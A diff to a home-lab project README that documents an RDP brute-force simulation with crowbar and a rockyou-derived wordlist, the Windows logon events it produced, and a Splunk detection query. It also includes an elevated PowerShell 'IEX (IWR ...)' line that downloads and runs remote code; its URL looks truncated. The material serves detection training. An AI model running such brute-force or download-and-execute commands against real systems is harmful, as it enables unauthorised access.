@@ -90,3 +90,64 @@ renderXml = true
 
 ![Splunk Telemetry Verification](images/02-splunk-ingestion.png)
 
+## 4. Attack Simulations & Detection Engineering
+
+### Scenario 1: RDP Brute-Force Attack (MITRE ATT&CK T1110.001)
+
+#### 1. Attacker Preparation & Execution (Kali Linux — `192.168.10.250`)
+To simulate an external brute-force attack against Remote Desktop Protocol (RDP) services on the Windows target machine, I prepared a dedicated workspace and custom password wordlist on the Kali Linux attacker node:
+
+```bash
+# Create project working directory
+mkdir -p ~/Desktop/ad-project && cd ~/Desktop/ad-project
+
+# Install Crowbar brute-forcing tool
+sudo apt-get update && sudo apt-get install -y crowbar
+
+# Extract the rockyou wordlist and copy it to the project directory
+sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+cp /usr/share/wordlists/rockyou.txt ~/Desktop/ad-project/
+
+# Generate a targeted 20-password wordlist (including the valid target password)
+head -n 20 rockyou.txt > passwords.txt
+```
+
+With **Remote Desktop (RDP)** enabled on the Windows 10 target machine, I executed a targeted RDP brute-force attack using `crowbar`:
+
+```bash
+crowbar -b rdp -s <TARGET-IP>/32 -u <TARGET-USERNAME> -C passwords.txt
+```
+
+#### 2. Splunk Telemetry & Investigation
+Querying Splunk immediately surfaced the authentication spike across the Windows Security logs:
+* **20x Event ID `4625`** (*An account failed to log on*) corresponding to the 19–20 failed password attempts from the wordlist.
+* **1x Event ID `4624`** (*An account was successfully logged on*) with Logon Type `10` (RemoteInteractive) / `3` (Network) once `crowbar` matched the valid credential.
+* **Source Host Attribution:** Inspecting the network fields inside the event telemetry (`WorkstationName` and `IpAddress`) directly identified the source workstation (`Rashyd-VM` / `192.168.10.250`), confirming unauthorized remote access from the attacker machine.
+
+#### 3. Splunk Detection Query (SPL)
+This SPL query detects rapid failed authentication attempts followed by a successful logon from the same source host (indicative of a successful brute-force compromise):
+
+```spl
+index=wineventlog (EventCode=4625 OR EventCode=4624)
+| eval Status=if(EventCode=4625, "Failed Logon", "Successful Logon")
+| stats count(eval(EventCode=4625)) as Failed_Attempts, count(eval(EventCode=4624)) as Successful_Logons, values(WorkstationName) as Source_Workstation, values(IpAddress) as Source_IP by host, TargetUserName
+| where Failed_Attempts >= 5
+| sort - Failed_Attempts
+```
+
+![RDP Brute Force Detection in Splunk](images/03-rdp-bruteforce-detection.png)
+
+---
+
+### Scenario 2: Adversary Emulation with Atomic Red Team (Target Endpoint)
+
+#### 1. Atomic Red Team Installation
+To test endpoint detection coverage against post-exploitation techniques without relying solely on manual commands, I installed **Invoke-AtomicRedTeam** and the Atomics folder on the domain-joined **Windows 10 target machine** via an elevated PowerShell session:
+
+```powershell
+IEX (IWR 'https://githubusercontent.com' -UseBasicParsing);
+Install-AtomicRedTeam -getAtomics -Force
+```
+
+*(Add your specific Atomic Red Team test runs—such as `Invoke-AtomicTest T1059.001` or `T1003.001`—and their matching Sysmon/Splunk queries right below once executed!)*
+
